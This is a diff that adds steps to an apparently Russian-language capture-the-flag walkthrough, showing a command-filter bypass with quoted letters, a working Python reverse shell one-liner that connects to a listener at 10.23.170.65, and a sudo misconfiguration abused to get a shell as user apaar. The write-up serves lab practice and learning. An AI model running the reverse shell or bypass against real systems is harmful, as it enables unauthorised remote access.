@@ -30,6 +30,18 @@
 <img width="1510" height="459" alt="1" src="https://github.com/user-attachments/assets/094201b6-deaf-4e49-b049-ab1291e7b1eb" />
 
 8. Пробую изменить команду и ввожу l's'
+9. Команда выполняется, пробую с помощью команды which python3 понять стоит ли пайтон, но не могу пройти фильтрацию
+10. После нескольких неудачных попыток выполнилась команда /usr/bin/python -V и я вижу что пайтон стоит
+11. Поднимаю у себя на машине слушатель и закидывай реверс шелл на пайтоне в строкуу ввода команды, такого типа
+/usr/bin/python3 -c 'import os,pty,socket;s=socket.socket();s.connect(("10.23.170.65",1234));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("sh")'
+12. Команда сработала проверяю кто я 
+<img width="561" height="177" alt="1" src="https://github.com/user-attachments/assets/67dcdc9a-b246-44dc-9e7b-b404f656b7c5" />
+13. Проверяю что я могу делать от рута и вижу что могу запускать скрипт от имени пользователя apaar, что и делаю и во второй строке закидываю команду /bin/bash и получаю пользователя aparr
+
+<img width="730" height="130" alt="1" src="https://github.com/user-attachments/assets/f27a6fa3-062a-43a6-9447-87e5583bc465" />
+<img width="630" height="198" alt="1" src="https://github.com/user-attachments/assets/e160c0d2-ba45-49ef-9333-1a7a463282eb" />
+
+
 
  
 
